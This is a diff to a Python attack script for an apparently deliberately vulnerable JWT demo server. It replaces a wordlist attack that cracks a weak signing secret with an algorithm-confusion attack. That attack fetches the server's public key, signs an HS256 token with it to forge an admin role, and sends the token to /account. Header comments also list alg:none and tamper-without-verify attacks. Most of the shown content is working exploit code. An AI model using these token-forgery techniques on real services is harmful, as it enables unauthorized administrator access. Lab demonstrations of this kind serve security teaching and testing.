@@ -1,6 +1,6 @@
 # Attack script for the deliberately-vulnerable JWT server (Server.js).
 # Demonstrates three server-side JWT vulnerabilities. Stdlib only.
-#   VULN 1 (/account): weak secret  -> crack it offline, forge a valid admin token
+#   VULN 1 (/account): alg confusion -> sign HS256 with the PUBLIC key as HMAC secret
 #   VULN 2 (/admin):   alg:none      -> send an unsigned admin token
 #   VULN 3 (/profile): decode-no-verify -> tamper the payload, keep the signature
 #
@@ -10,7 +10,6 @@
 import base64, hashlib, hmac, json, os, urllib.request, urllib.error
 
 BASE = os.environ.get("TARGET", "http://localhost:3000")
-WORDLIST = ["secret", "password", "admin", "changeme", "key", "jwt", "mysecretkey"]
 
 # JWT Helpers
 def b64u(raw):
@@ -51,14 +50,12 @@ def login():
 
 
 # vulnerability 1
-def attack_weak_secret(captured_token):
-    header_b, body_b, sig_b = captured_token.split(".")
-    signing_input = (header_b + "." + body_b).encode()
-    key = next((w for w in WORDLIST if sign(signing_input, w).decode() == sig_b), None)
-    if not key:
-        return None, "secret not in wordlist"
-    forged = make_jwt({"user": "attacker", "role": "admin"}, key)
-    return get("/account", forged) + (key,)
+def attack_alg_confusion():
+    # The public key is public: fetch it and use its bytes as the HMAC secret.
+    with urllib.request.urlopen(BASE + "/public-key") as r:
+        public_key = r.read().decode()
+    forged = make_jwt({"user": "attacker", "role": "admin"}, public_key, alg="HS256")
+    return get("/account", forged)
 
 
 # vulnerability 2
@@ -78,8 +75,8 @@ def main():
     token = login()  # a legit user token the attacker has sniffed
     ok = True
 
-    status, body, key = attack_weak_secret(token)
-    print(f"[VULN 1] cracked secret = {key!r} -> /account {status}: {body}")
+    status, body = attack_alg_confusion()
+    print(f"[VULN 1] alg confusion   -> /account {status}: {body}")
     ok &= status == 200
 
     status, body = attack_alg_none()
